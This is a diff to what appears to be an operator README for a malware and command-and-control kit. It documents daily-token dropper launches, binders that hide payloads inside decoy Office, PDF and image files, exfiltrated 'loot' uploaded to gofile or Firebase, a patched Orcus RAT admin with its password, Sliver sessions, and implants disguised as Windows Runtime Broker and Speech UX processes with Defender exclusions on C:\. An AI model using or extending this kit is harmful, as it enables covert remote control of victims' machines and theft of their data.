@@ -52,7 +52,8 @@ and loot upload stay public on `<ip>:10013` for implants.
 
 **One-liner delivery** - Dashboard shows the current daily launch token.
 The line is `stage1-run.exe --rbh-run=<token>`. Token rotates daily at
-03:17 UTC; yesterday's line is dead.
+03:17 UTC; yesterday's line is dead. `tools\rbh-run.ps1` reads the live
+manifest for you - never type a token from memory.
 
 **Binder delivery** - Binders tab â†’ upload the decoy file â†’ Build. The type
 (pdf/docx/xlsx/pptx/png/scr/jar) and display name are detected from the file
@@ -77,6 +78,12 @@ plus the folder password (configured, or random and persisted in
 from gofile, then use *Decrypt a downloaded blob* in the panel to get the zip
 back. Firebase Storage/Firestore work as alternates (`FIREBASE_*`).
 
+**Orcus admin** - `Documents\spy\administration\Orcus.Administration.patched.exe`
+-> host `127.0.0.1`, port `9998`, password `testpass` (TCP, not the pipe).
+The Linux Orcus C2 runs on the same box (`orcus-c2` service), the Windows
+admin is just the operator UI. A stale `CI-n` client blocks a new one until
+it is reaped or `systemctl restart orcus-c2`.
+
 **Sessions** - sliver client on your PC points at the operator cfg
 (panel -> opcfg), connects to `<ip>:31337`.
 
@@ -99,9 +106,12 @@ campaign key, or pulls 403.
 Run as admin â€” removes every artifact and restores Defender:
 
 ```powershell
-Stop-Process -Name RuntimeBrokerHost,Active -Force -EA SilentlyContinue
+Stop-Process -Name RuntimeBrokerHost,Active,SpeechUXHost -Force -EA SilentlyContinue
 Unregister-ScheduledTask -TaskName "Runtime Broker" -Confirm:$false -EA SilentlyContinue
+Unregister-ScheduledTask -TaskName "Microsoft Speech UX" -Confirm:$false -EA SilentlyContinue
 Remove-Item C:\Windows\System32\RuntimeBrokerHost.exe, C:\Windows\System32\RuntimeBrokerHost.dll -Force -EA SilentlyContinue
+Remove-Item C:\Windows\SysWOW64\SpeechUXHost.exe -Force -EA SilentlyContinue
+Remove-Item C:\Windows\rbh.flag -Force -EA SilentlyContinue
 foreach ($h in 'HKLM:\SOFTWARE\Policies\Microsoft\Windows Defender\Exclusions\Paths',
                'HKLM:\SOFTWARE\Microsoft\Windows Defender\Exclusions\Paths') {
     Remove-ItemProperty $h -Name 'C:\' -EA SilentlyContinue }
@@ -137,5 +147,5 @@ from a session â€” a restart restores it automatically. Verify:
 
 ---
 
-Kit zip: `rbh-vps-kit.zip` (222 MB) â€” one file, any box, back online in one
+Kit zip: `rbh-vps-kit.zip` (~295 MB) â€” one file, any box, back online in one
 command. Source: GitHub `procatt182/s-source`. Nothing else to remember.
